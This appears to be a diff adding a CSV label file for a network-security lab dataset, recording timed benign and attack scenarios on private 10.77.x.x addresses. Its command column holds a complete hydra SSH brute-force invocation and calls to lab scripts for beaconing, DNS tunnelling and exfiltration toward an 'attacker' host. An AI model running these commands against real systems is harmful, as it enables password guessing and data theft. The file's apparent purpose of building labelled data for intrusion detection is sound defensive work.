@@ -1,0 +1,7 @@
+scenario,label,start_utc,end_utc,attacker_ip,target_ip,command
+benign_web,benign,2026-12-10T21:09:23.194Z,2026-12-10T21:10:04.733Z,10.77.1.100,10.77.0.10,"client: /lab/benign_web.sh 10.77.0.10 40"
+beaconing,attack,2026-12-10T21:10:40.035Z,2026-12-10T21:11:42.762Z,10.77.0.99,10.77.1.107,"victim: python3 /lab/beacon.py 10.77.0.99 60 5"
+dns_tunnel,attack,2026-12-10T21:12:18.129Z,2026-12-10T21:12:58.423Z,10.77.0.99,10.77.1.109,"victim: python3 /lab/dns_tunnel.py 10.77.0.99 40 8"
+exfiltration,attack,2026-12-10T21:13:33.821Z,2026-12-10T21:13:44.329Z,10.77.0.99,10.77.1.108,"victim: python3 /lab/exfil.py 10.77.0.99 20 1 0.5"
+ssh_bruteforce,attack,2026-12-10T21:14:19.706Z,2026-12-10T21:15:19.877Z,10.77.1.104,10.77.0.10,"attacker: timeout 60 hydra -I -q -L /lab/users.txt -P /lab/passwords.txt -t 4 -f ssh://10.77.0.10 || true"
+benign_web,benign,2026-12-10T21:15:55.268Z,2026-12-10T21:16:35.726Z,10.77.2.100,10.77.0.10,"client: /lab/benign_web.sh 10.77.0.10 40"
